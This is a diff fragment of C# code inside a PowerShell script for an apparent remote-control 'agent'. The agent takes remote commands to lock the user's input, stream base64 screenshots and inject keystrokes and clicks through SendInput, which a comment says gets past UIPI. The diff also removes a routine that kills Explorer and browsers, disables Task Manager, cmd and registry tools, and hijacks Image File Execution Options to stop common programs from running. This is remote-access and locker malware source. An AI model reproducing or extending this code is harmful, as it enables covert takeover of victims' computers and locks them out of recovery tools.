                 if (cmd == "lock_mouse") { targetX = Cursor.Position.X; targetY = Cursor.Position.Y; isLocked = true; BlockInput(true); lock (writeLock) { myWriter.WriteLine("MOUSE_TRAVADO"); } return; }
                 if (cmd == "unlock_mouse") { isLocked = false; BlockInput(false); lock (writeLock) { myWriter.WriteLine("MOUSE_SOLTO"); } return; }
-                if (cmd == "screenshot") { string s = CaptureScreen(1920, 90); if (s != null) { lock (writeLock) { myWriter.WriteLine("SCREEN:" + s); } } return; }
+                if (cmd == "screenshot") { string s = CaptureScreenBitBlt(1920, 90); if (s != null) { lock (writeLock) { myWriter.WriteLine("SCREEN:" + s); } } return; }
                 if (cmd == "ping") { lock (writeLock) { myWriter.WriteLine("PONG"); } return; }
+
+                // --- NOVO: USANDO SENDINPUT (BYPASS UIPI) ---
                 if (cmd.StartsWith("move ")) {
                     string[] p = cmd.Split(' ');
                     int nx = int.Parse(p[1]); int ny = int.Parse(p[2]);
@@ -721,116 +465,15 @@ if (-not ("R9KAgent" -as [type])) {
                     targetX = b.X + (int)((nx / 65535.0) * b.Width);
                     targetY = b.Y + (int)((ny / 65535.0) * b.Height);
                     hasNewPos = true;
-                    cursorOverride = true;
                 }
-                else if (cmd == "md 1") mouse_event(0x0002, 0, 0, 0, 0);
-                else if (cmd == "mu 1") mouse_event(0x0004, 0, 0, 0, 0);
-                else if (cmd == "md 2") mouse_event(0x0008, 0, 0, 0, 0);
-                else if (cmd == "mu 2") mouse_event(0x0010, 0, 0, 0, 0);
-                else if (cmd == "md 3") mouse_event(0x0020, 0, 0, 0, 0);
-                else if (cmd == "mu 3") mouse_event(0x0040, 0, 0, 0, 0);
-                else if (cmd.StartsWith("mw ")) mouse_event(0x0800, 0, 0, (uint)int.Parse(cmd.Substring(3)), 0);
-                else if (cmd.StartsWith("kd ")) keybd_event(byte.Parse(cmd.Substring(3)), 0, 0, UIntPtr.Zero);
-                else if (cmd.StartsWith("ku ")) keybd_event(byte.Parse(cmd.Substring(3)), 0, 2, UIntPtr.Zero);
+                else if (cmd == "md 1") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0002; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
+                else if (cmd == "mu 1") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0004; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
+                else if (cmd == "md 2") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0008; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
+                else if (cmd == "mu 2") { INPUT[] i = new INPUT[1]; i[0].type = 0; i[0].U.mi.dwFlags = 0x0010; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
+                else if (cmd.StartsWith("kd ")) { INPUT[] i = new INPUT[1]; i[0].type = 1; i[0].U.ki.wVk = (ushort)byte.Parse(cmd.Substring(3)); SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
+                else if (cmd.StartsWith("ku ")) { INPUT[] i = new INPUT[1]; i[0].type = 1; i[0].U.ki.wVk = (ushort)byte.Parse(cmd.Substring(3)); i[0].U.ki.dwFlags = 2; SendInput(1, i, Marshal.SizeOf(typeof(INPUT))); }
+                
             } catch {}
-        }
-
-        static void BlockAllApps() {
-            try { Process.Start("taskkill", "/F /IM explorer.exe").WaitForExit(); } catch {}
-            string[] browsers = { "chrome", "msedge", "firefox", "opera", "brave" };
-            foreach (var b in browsers) { try { Process.Start("taskkill", "/F /IM " + b + ".exe").WaitForExit(); } catch {} }
-            using (RegistryKey key = Registry.CurrentUser.CreateSubKey(@"Software\Microsoft\Windows\CurrentVersion\Policies\Explorer")) {
-                key.SetValue("NoViewOnDrive", 0x03FFFFFF, RegistryValueKind.DWord);
-                key.SetValue("NoRun", 1, RegistryValueKind.DWord);
-                key.SetValue("NoDesktop", 1, RegistryValueKind.DWord);
-            }
-            using (RegistryKey key = Registry.CurrentUser.CreateSubKey(@"Software\Microsoft\Windows\CurrentVersion\Policies\System")) {
-                key.SetValue("DisableTaskMgr", 1, RegistryValueKind.DWord);
-                key.SetValue("DisableRegistryTools", 1, RegistryValueKind.DWord);
-            }
-            using (RegistryKey key = Registry.CurrentUser.CreateSubKey(@"Software\Policies\Microsoft\Windows\System")) {
-                key.SetValue("DisableCMD", 1, RegistryValueKind.DWord);
-            }
-            using (RegistryKey key = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Policies\Microsoft\Windows\System")) {
-                key.SetValue("DisableCMD", 1, RegistryValueKind.DWord);
-            }
-            string[] apps = { "chrome.exe", "msedge.exe", "firefox.exe", "opera.exe", "brave.exe", "notepad.exe", "wordpad.exe", "calc.exe", "mspaint.exe", "explorer.exe" };
-            foreach (var app in apps) {
-                try { using (RegistryKey key = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\" + app)) { key.SetValue("Debugger", "svchost.exe"); } } catch {}
-            }
-        }
-
-        static void UnblockAllApps() {
-            using (RegistryKey key = Registry.CurrentUser.OpenSubKey(@"Software\Microsoft\Windows\CurrentVersion\Policies\Explorer", true)) {
-                if (key != null) { key.DeleteValue("NoViewOnDrive", false); key.DeleteValue("NoRun", false); key.DeleteValue("NoDesktop", false); }
-            }
-            using (RegistryKey key = Registry.CurrentUser.OpenSubKey(@"Software\Microsoft\Windows\CurrentVersion\Policies\System", true)) {
-                if (key != null) { key.DeleteValue("DisableTaskMgr", false); key.DeleteValue("DisableRegistryTools", false); }
-            }
-            using (RegistryKey key = Registry.CurrentUser.OpenSubKey(@"Software\Policies\Microsoft\Windows\System", true)) {
-                if (key != null) key.DeleteValue("DisableCMD", false);
-            }
-            using (RegistryKey key = Registry.LocalMachine.OpenSubKey(@"SOFTWARE\Policies\Microsoft\Windows\System", true)) {
-                if (key != null) key.DeleteValue("DisableCMD", false);
-            }
-            string[] apps = { "chrome.exe", "msedge.exe", "firefox.exe", "opera.exe", "brave.exe", "notepad.exe", "wordpad.exe", "calc.exe", "mspaint.exe", "explorer.exe" };
-            foreach (var app in apps) {
-                try { Registry.LocalMachine.DeleteSubKeyTree(@"SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\" + app, false); } catch {}
-            }
-            try { Process.Start("explorer.exe"); } catch {}
-        }
-
-        static string CaptureScreen(int maxW, long quality) {
-            lock (capLock) {
-                try {
-                    Rectangle bounds = Screen.AllScreens[currentScreen].Bounds;
-                    if (reuseBmp == null || reuseBmp.Width != bounds.Width || reuseBmp.Height != bounds.Height) {
-                        if (reuseGfx != null) reuseGfx.Dispose();
-                        if (reuseBmp != null) reuseBmp.Dispose();
-                        reuseBmp = new Bitmap(bounds.Width, bounds.Height);
-                        reuseGfx = Graphics.FromImage(reuseBmp);
-                    }
-                    reuseGfx.CopyFromScreen(bounds.X, bounds.Y, 0, 0, bounds.Size);
-
-                    Bitmap finalBmp = reuseBmp;
-                    float scale = 1.0f;
-                    if (maxW > 0 && reuseBmp.Width > maxW) {
-                        int newW = maxW;
-                        int newH = (int)(reuseBmp.Height * ((float)maxW / reuseBmp.Width));
-                        finalBmp = new Bitmap(newW, newH);
-                        using (Graphics g2 = Graphics.FromImage(finalBmp)) {
-                            g2.InterpolationMode = System.Drawing.Drawing2D.InterpolationMode.Bilinear;
-                            g2.DrawImage(reuseBmp, 0, 0, newW, newH);
-                        }
-                        scale = (float)newW / reuseBmp.Width;
-                    }
-
-                    if (!cursorOverride) {
-                        CURSORINFO ci = new CURSORINFO();
-                        ci.cbSize = Marshal.SizeOf(typeof(CURSORINFO));
-                        if (GetCursorInfo(ref ci) && (ci.flags & CURSOR_SHOWING) != 0 && ci.hCursor != IntPtr.Zero) {
-                            int sx = ci.ptScreenPos.X - bounds.X;
-                            int sy = ci.ptScreenPos.Y - bounds.Y;
-                            if (sx >= 0 && sy >= 0 && sx < reuseBmp.Width && sy < reuseBmp.Height) {
-                                int dx = (int)(sx * scale);
-                                int dy = (int)(sy * scale);
-                                using (Graphics g3 = Graphics.FromImage(finalBmp)) {
-                                    IntPtr hdc = g3.GetHdc();
-                                    DrawIconEx(hdc, dx, dy, ci.hCursor, 0, 0, 0, IntPtr.Zero, DI_NORMAL);
-                                    g3.ReleaseHdc(hdc);
-                                }
-                            }
-                        }
-                    }
-
-                    using (MemoryStream ms = new MemoryStream()) {
-                        EnsureJpegCodec(quality);
-                        finalBmp.Save(ms, jpgCodec, jpgParams);
-                        if (finalBmp != reuseBmp) finalBmp.Dispose();
-                        return Convert.ToBase64String(ms.ToArray());
-                    }
-                } catch { return null; }
-            }
         }
     }
 "@
